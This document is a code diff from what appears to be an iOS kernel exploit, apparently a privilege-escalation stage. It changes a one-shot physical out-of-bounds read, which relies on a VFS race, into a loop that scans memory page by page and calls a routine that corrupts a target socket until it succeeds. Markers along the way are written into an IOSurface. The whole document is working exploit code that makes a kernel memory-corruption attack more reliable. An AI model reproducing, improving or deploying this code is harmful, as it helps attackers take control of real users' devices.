@@ -1419,20 +1419,18 @@
       uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n); // "MLK\0\0\0\0\0"
       surface_mlock(search_mapping_address, search_mapping_size);
       uwrite64(_marker_surface + 0x3F08n, 0x53434e0000000000n); // "SCN\0\0\0\0\0"
-      // Single VFS race at offset 0
-      kr = physical_oob_read_mo(memory_object, 0n, oob_size, oob_offset, read_buffer);
-      // Dump first 64 bytes of read_buffer to IOSurface markers for diagnosis
-      uwrite64(_marker_surface + 0x3F08n, 0x44554d5000000000n); // "DUMP"
-      uwrite64(_marker_surface + 0x3F60n, uread64(read_buffer + 0x00n));
-      uwrite64(_marker_surface + 0x3F68n, uread64(read_buffer + 0x08n));
-      uwrite64(_marker_surface + 0x3F40n, uread64(read_buffer + 0x10n));
-      uwrite64(_marker_surface + 0x3F48n, uread64(read_buffer + 0x18n));
-      uwrite64(_marker_surface + 0x3F50n, uread64(read_buffer + 0x20n));
-      uwrite64(_marker_surface + 0x3F58n, uread64(read_buffer + 0x28n));
-      // Also try find_and_corrupt_socket
-      let fac_result = find_and_corrupt_socket(memory_object, 0n, read_buffer, write_buffer, target_inp_gencnt_list, false);
-      uwrite64(_marker_surface + 0x3F10n, fac_result);
-      uwrite64(_marker_surface + 0x3F08n, 0x4641435800000000n); // "FACX" — done
+      let seeking_offset = 0n;
+      while (seeking_offset < search_mapping_size) {
+        kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
+        uwrite64(_marker_surface + 0x3F08n, 0x4b52573100000000n + (seeking_offset << 32n));
+        let fac_result = find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false);
+        uwrite64(_marker_surface + 0x3F68n, fac_result);
+        if (fac_result == 0n) {
+          success = true;
+          break;
+        }
+        seeking_offset += PAGE_SIZE;
+      }
       uwrite64(_marker_surface + 0x3F08n, 0x524c534500000000n); // "RLSE\0\0\0\0"
       // Skip sockets_release — mach_port_deallocate can hang after VFS race
       uwrite64(_marker_surface + 0x3F08n, 0x444f4e4500000000n); // "DONE\0\0\0\0" — pe_v1 complete
